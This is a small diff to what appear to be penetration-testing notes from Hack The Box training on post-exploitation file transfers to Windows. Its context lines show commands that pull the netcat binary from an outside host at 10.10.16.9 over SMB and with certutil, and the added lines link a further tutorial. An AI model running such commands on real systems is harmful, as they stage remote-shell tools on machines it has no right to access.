@@ -35,3 +35,5 @@ copy \\10.10.16.9\kali\nc.exe nc.exe
 ```
 certutil -urlcache -f http://10.10.16.9/nc.exe nc.exe
 ```
+### HTB Academy Module
+or this one https://isroot.nl/2018/07/09/post-exploitation-file-transfers-on-windows-the-manual-way/
